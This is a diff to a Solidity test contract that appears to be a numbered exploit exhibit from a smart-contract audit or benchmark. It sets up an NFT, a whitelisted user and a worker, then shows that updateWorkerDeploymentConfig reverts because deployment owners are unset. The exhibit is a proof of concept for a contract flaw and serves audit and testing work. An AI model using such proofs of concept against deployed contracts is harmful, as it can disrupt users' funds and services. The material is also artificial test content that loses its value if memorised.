@@ -1,41 +1,47 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
-
 import "./ExhibitHarness.sol";
 import "../MockERC721.sol";
 
 contract Exploit_293_L06_r1 is ExhibitHarness {
-    function exploit() internal override {
-        _impact("token_decimals", 18);
+    MockERC721 nft;
+    address user;
+    address worker;
 
-        address user = address(0xB0B);
-        uint256 tokenId = 1;
+    function _setup() private {
+        uint256 pk = 0xB0B;
+        user = vm.addr(pk);
+        worker = address(0x1234);
 
-        MockERC721 nft = new MockERC721();
+        nft = new MockERC721();
         blueprint.setNFTContractAddress(address(nft));
-        nft.mint(user, tokenId);
+        nft.mint(user, 1);
 
         blueprint.addWhitelistAddress(user);
         blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), 0);
+    }
 
-        string memory base64Proposal = "proposal";
-        string memory serverURL = "https://example.com";
+    function exploit() internal override {
+        _impact("token_decimals", 18);
+        _setup();
 
         vm.prank(user);
         bytes32 requestID = blueprint.createAgentWithWhitelistUsers(
-            projectId, base64Proposal, workerAddress, serverURL, tokenId
+            projectId, "proposal", address(0), "url", 1
         );
 
+        vm.prank(worker);
+        blueprint.submitDeploymentRequest(projectId, requestID);
+
         vm.prank(user);
-        (bool ok, ) = address(blueprint).call(
+        (bool ok,) = address(blueprint).call(
             abi.encodeWithSignature(
                 "updateWorkerDeploymentConfig(address,bytes32,bytes32,string)",
-                address(mockToken),
-                projectId,
-                requestID,
-                "newConfig"
+                address(mockToken), projectId, requestID, "newconfig"
             )
         );
-        assertFalse(ok, "update should fail due to missing deployment owner");
+        // Harmful outcome: update should revert due to unset deploymentOwners.
+        assertFalse(ok, "update succeeded; deploymentOwners was set");
     }
 }
